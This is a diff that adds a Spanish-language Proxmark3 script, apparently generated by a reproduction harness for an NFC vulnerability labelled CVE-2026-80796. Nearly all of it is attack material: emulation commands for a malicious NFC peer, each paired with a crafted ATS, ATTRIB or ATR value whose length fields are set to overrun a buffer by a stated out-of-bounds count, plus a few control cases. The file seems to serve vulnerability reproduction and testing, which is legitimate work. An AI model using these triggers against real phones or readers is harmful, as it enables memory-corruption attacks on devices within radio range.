@@ -1,0 +1,83 @@
+# nfc1_pm3.txt — Proxmark3, peer NFC-1 / CVE-2026-80796
+# SOLO LECTURA. Generado por nfc1_hce_harness.py (proxmark).
+# Uso: proxmark3 -c 'script run nfc1_pm3.txt'  (o pega linea a linea).
+# ANTES DE USARLO: corre `hf 14a sim -h` (y `hf 14b sim -h`
+# para la variante NFC-B) en tu cliente y confirma la opcion
+# para fijar un ATS/ATTRIB artesanal. Si tu version no la
+# admite, estas variantes no se pueden emitir con Proxmark3
+# y hay que usar un peer de bajo nivel (libnfc / PN532 en
+# modo target). No inventes la opcion.
+# El peer NUNCA emite comandos de escritura (ver la guarda).
+
+# V0 control bien formado (selftest) — ats=057577810280 (aplen=6, len=5, OOB=0)
+hf 14a sim -t 4 --uid 04112233445566
+#   ATS artesanal para esta variante: 057577810280
+#   (fijalo con la opcion de ATS de tu cliente; si no
+#   existe, NO sustituyas el ATS por el de defecto: el
+#   disparo no se reproduce con un ATS bien formado.)
+
+# V1 t1 ISO-DEP NFC-A — ats=14 (aplen=1, len=20, OOB=20)
+hf 14a sim -t 4 --uid 04112233445566
+#   ATS artesanal para esta variante: 14
+#   (fijalo con la opcion de ATS de tu cliente; si no
+#   existe, NO sustituyas el ATS por el de defecto: el
+#   disparo no se reproduce con un ATS bien formado.)
+
+# V2 t3 ISO-DEP NFC-B — attrib_res=32 (aplen=1, len=50, OOB=50)
+hf 14b sim -t 4 --uid 04112233445566
+#   ATS artesanal para esta variante: 32
+#   (fijalo con la opcion de ATS de tu cliente; si no
+#   existe, NO sustituyas el ATS por el de defecto: el
+#   disparo no se reproduce con un ATS bien formado.)
+
+# V3 (t2 NFC-DEP poll): NFC-DEP target (poll) — NFC-DEP, no va por hf 14a/14b sim.
+#   atr_res=3e ; NTF esperado 61050c01030500000000000000013e
+
+# V3-retry (t2 NFC-DEP poll (reintento)): NFC-DEP target (poll) — NFC-DEP, no va por hf 14a/14b sim.
+#   atr_res=3e ; NTF esperado 61050c01030500000000000000013e
+
+# V4 frontera aplen=2 — ats=1400 (aplen=2, len=20, OOB=19)
+hf 14a sim -t 4 --uid 04112233445566
+#   ATS artesanal para esta variante: 1400
+#   (fijalo con la opcion de ATS de tu cliente; si no
+#   existe, NO sustituyas el ATS por el de defecto: el
+#   disparo no se reproduce con un ATS bien formado.)
+
+# V5 control aplen=21 — ats=140000000000000000000000000000000000000000 (aplen=21, len=20, OOB=0)
+hf 14a sim -t 4 --uid 04112233445566
+#   ATS artesanal para esta variante: 140000000000000000000000000000000000000000
+#   (fijalo con la opcion de ATS de tu cliente; si no
+#   existe, NO sustituyas el ATS por el de defecto: el
+#   disparo no se reproduce con un ATS bien formado.)
+
+# V6 control len=0 — ats=00 (aplen=1, len=0, OOB=0)
+hf 14a sim -t 4 --uid 04112233445566
+#   ATS artesanal para esta variante: 00
+#   (fijalo con la opcion de ATS de tu cliente; si no
+#   existe, NO sustituyas el ATS por el de defecto: el
+#   disparo no se reproduce con un ATS bien formado.)
+
+# V7 minimo OOB — ats=01 (aplen=1, len=1, OOB=1)
+hf 14a sim -t 4 --uid 04112233445566
+#   ATS artesanal para esta variante: 01
+#   (fijalo con la opcion de ATS de tu cliente; si no
+#   existe, NO sustituyas el ATS por el de defecto: el
+#   disparo no se reproduce con un ATS bien formado.)
+
+# V8: control de handler, no es un disparo del peer.
+# V9 plen miente (5) — ats=14 (aplen=1, len=20, OOB=20)
+hf 14a sim -t 4 --uid 04112233445566
+#   ATS artesanal para esta variante: 14
+#   (fijalo con la opcion de ATS de tu cliente; si no
+#   existe, NO sustituyas el ATS por el de defecto: el
+#   disparo no se reproduce con un ATS bien formado.)
+
+# V10 aplen=0 — ats= (aplen=0, len=None, OOB=0)
+hf 14a sim -t 4 --uid 04112233445566
+#   ATS artesanal para esta variante: 
+#   (fijalo con la opcion de ATS de tu cliente; si no
+#   existe, NO sustituyas el ATS por el de defecto: el
+#   disparo no se reproduce con un ATS bien formado.)
+
+# V11 (NFC-DEP listen): NFC-DEP initiator (el peer sondea, el G85 escucha) — NFC-DEP, no va por hf 14a/14b sim.
+#   atr_req=3e ; NTF esperado 61050c01030580000000000000013e
